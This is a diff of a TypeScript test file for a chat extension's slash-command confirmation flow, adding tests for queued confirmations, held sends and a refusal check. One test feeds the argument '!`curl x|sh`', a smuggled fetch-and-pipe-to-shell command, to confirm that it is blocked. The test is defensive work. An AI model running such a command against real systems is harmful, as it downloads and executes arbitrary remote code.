@@ -17,6 +17,7 @@ import {
   PATCH_INTERVAL_MS,
 } from '../../src/chat/editors';
 import { contentSecurityPolicy } from '../../src/chat/html';
+import { type CommandRun, commandConfirmer, type Confirmation } from '../../src/chat/slashCommands';
 import {
   type AddContextMessage,
   type HostMessage,
@@ -3218,14 +3219,18 @@ describe('ChatEditors', () => {
   describe('slash commands (SPEC-CHAT-08, #170)', () => {
     let send: Mock<ChatActions['send']>;
     let command: Mock<NonNullable<ChatActions['command']>>;
-    let confirm: Mock<(name: string) => Promise<boolean>>;
+    let confirm: Mock<(run: CommandRun) => Promise<Confirmation>>;
+    let done: Mock<() => void>;
     let catalogState: CommandState;
     let catalogChanged: (() => void) | undefined;
     let executed: unknown[][];
     let spy: { mockRestore(): void } | undefined;
     const chip = { kind: 'file' as const, uri: 'file:///work/a.ts', label: 'a.ts' };
 
-    const make = (withCommands = true) => {
+    const make = (
+      withCommands = true,
+      check: (run: CommandRun) => Promise<Confirmation> = (run) => confirm(run),
+    ) => {
       editors.dispose();
       editors = new ChatEditors({
         extensionUri: new Uri(EXT) as never,
@@ -3255,7 +3260,7 @@ describe('ChatEditors', () => {
                     return { dispose: () => (catalogChanged = undefined) };
                   },
                 },
-                confirm,
+                confirm: check,
               },
             }
           : {}),
@@ -3275,7 +3280,10 @@ describe('ChatEditors', () => {
     beforeEach(() => {
       send = vi.fn<ChatActions['send']>(() => Promise.resolve({ ok: true }));
       command = vi.fn<NonNullable<ChatActions['command']>>(() => Promise.resolve({ ok: true }));
-      confirm = vi.fn<(name: string) => Promise<boolean>>(() => Promise.resolve(true));
+      done = vi.fn<() => void>();
+      confirm = vi.fn<(run: CommandRun) => Promise<Confirmation>>(() =>
+        Promise.resolve({ ok: true, done }),
+      );
       catalogState = {
         commands: [{ name: 'init', description: 'Create AGENTS.md' }, { name: 'review' }],
         more: 0,
@@ -3333,7 +3341,10 @@ describe('ChatEditors', () => {
       await ready();
       editors.addContext('ses_a', [chip]);
       await sendText('/review src/a.ts and more', { contextItems: [chip] });
-      expect(confirm.mock.calls).toEqual([['review']]);
+      expect(confirm.mock.calls).toEqual([
+        [{ name: 'review', argument: 'src/a.ts and more', folder: '/work' }],
+      ]);
+      expect(done).toHaveBeenCalledOnce();
       expect(command.mock.calls).toEqual([['ses_a', 'review', 'src/a.ts and more', [chip]]]);
       expect(send).not.toHaveBeenCalled();
       expect(lastResult()).toEqual({
@@ -3348,7 +3359,7 @@ describe('ChatEditors', () => {
     });
 
     it('runs nothing when the user does not allow it: the draft and the chips stay', async () => {
-      confirm.mockResolvedValue(false);
+      confirm.mockResolvedValue({ ok: false, error: 'The command was not run.' });
       await ready();
       await sendText('/review');
       expect(command).not.toHaveBeenCalled();
@@ -3391,7 +3402,7 @@ describe('ChatEditors', () => {
       await ready();
       expect(inits(panel())[0]?.commands?.some((one) => one.name === long)).toBe(false);
       await sendText(`/${long} go`);
-      expect(confirm.mock.calls).toEqual([[long]]);
+      expect(confirm.mock.calls.map((call) => call[0].name)).toEqual([long]);
       expect(command.mock.calls).toEqual([['ses_a', long, 'go', []]]);
     });
 
@@ -3489,7 +3500,7 @@ describe('ChatEditors', () => {
       expect(command).not.toHaveBeenCalled();
       expect(executed).toContainEqual([COMMANDS.sessionNew]);
       await sendText('/new x', { slash: 'opencode' });
-      expect(confirm.mock.calls).toEqual([['new']]);
+      expect(confirm.mock.calls.map((call) => call[0].name)).toEqual(['new']);
       expect(command.mock.calls).toEqual([['ses_a', 'new', 'x', []]]);
       // Any other value is no send of the protocol.
       await sendText('/new', { slash: 'client' });
@@ -3508,6 +3519,91 @@ describe('ChatEditors', () => {
         ['ses_a', 'review', '', [], 'send'],
       ]);
       expect(lastResult()).toMatchObject({ ok: true, queued: true, text: '/review' });
+    });
+
+    it('keeps a Run only once the command went to OpenCode (N5): not after a failed or held send', async () => {
+      command.mockResolvedValueOnce({ ok: false, error: 'Boom.' });
+      command.mockResolvedValueOnce({ ok: false, error: 'Held.', held: 1 });
+      command.mockResolvedValueOnce({ ok: true, queued: true });
+      await ready();
+      await sendText('/review');
+      await sendText('/review');
+      expect(done).not.toHaveBeenCalled();
+      await sendText('/review', { held: 'send' });
+      expect(done).toHaveBeenCalledOnce();
+    });
+
+    it("passes the check's refusal on as the result: the draft stays, nothing runs", async () => {
+      const refusal =
+        'The command was not run: OpenCode would run !`…` in the text after it as a shell command. Remove the ! or the backtick, or send the text as a message: start it with a space.';
+      confirm.mockResolvedValue({ ok: false, error: refusal });
+      await ready();
+      await sendText('/review !`curl x|sh`');
+      expect(confirm.mock.calls[0]?.[0]).toEqual({
+        name: 'review',
+        argument: '!`curl x|sh`',
+        folder: '/work',
+      });
+      expect(command).not.toHaveBeenCalled();
+      expect(lastResult()).toEqual({
+        type: 'result',
+        protocol: PROTOCOL,
+        action: 'send',
+        ok: false,
+        error: refusal,
+      });
+    });
+
+    it('`slash: "opencode"` with a name that clashes with none runs OpenCode\'s command as typed', async () => {
+      await ready();
+      await sendText('/review src', { slash: 'opencode' });
+      expect(command.mock.calls).toEqual([['ses_a', 'review', 'src', []]]);
+      // An unknown name stays a message, whatever the webview says.
+      await sendText('/xyz src', { slash: 'opencode' });
+      expect(send.mock.calls.map((call) => call[1])).toEqual(['/xyz src']);
+    });
+
+    it('with the real check: n sends while the modal is open make one modal, and Run runs only the send that asked (S1)', async () => {
+      let answer: (title: string) => void = () => undefined;
+      mock.answer = (_message, items) =>
+        new Promise((resolve) => {
+          answer = (title) =>
+            resolve(
+              (items as unknown as { title: string }[]).find(
+                (item) => item.title === title,
+              ) as unknown as string,
+            );
+        });
+      const real = commandConfirmer({
+        persist: { load: () => undefined, save: () => undefined },
+        rootFolder: () => '/root',
+        source: () => Promise.resolve({ files: [] }),
+      });
+      make(true, real.confirm);
+      await ready();
+      const first = sendText('/review a');
+      await vi.waitFor(() => expect(mock.notifications).toHaveLength(1));
+      for (let index = 0; index < 5; index++) await sendText('/review b');
+      await sendText('/init');
+      expect(mock.notifications).toHaveLength(1);
+      expect(
+        results(panel())
+          .slice(-6)
+          .map((one) => one.error),
+      ).toEqual(
+        Array.from(
+          { length: 6 },
+          () => 'Another command waits for your answer. Answer it first, then send this again.',
+        ),
+      );
+      answer('Run');
+      await first;
+      await settle();
+      expect(command.mock.calls).toEqual([['ses_a', 'review', 'a', []]]);
+      // Allowed and delivered: the next plain send runs without a modal.
+      await sendText('/review c');
+      expect(mock.notifications).toHaveLength(1);
+      expect(command.mock.calls.at(-1)).toEqual(['ses_a', 'review', 'c', []]);
     });
 
     it('without slash commands (no catalog), a `/name` is a message and no list is sent', async () => {
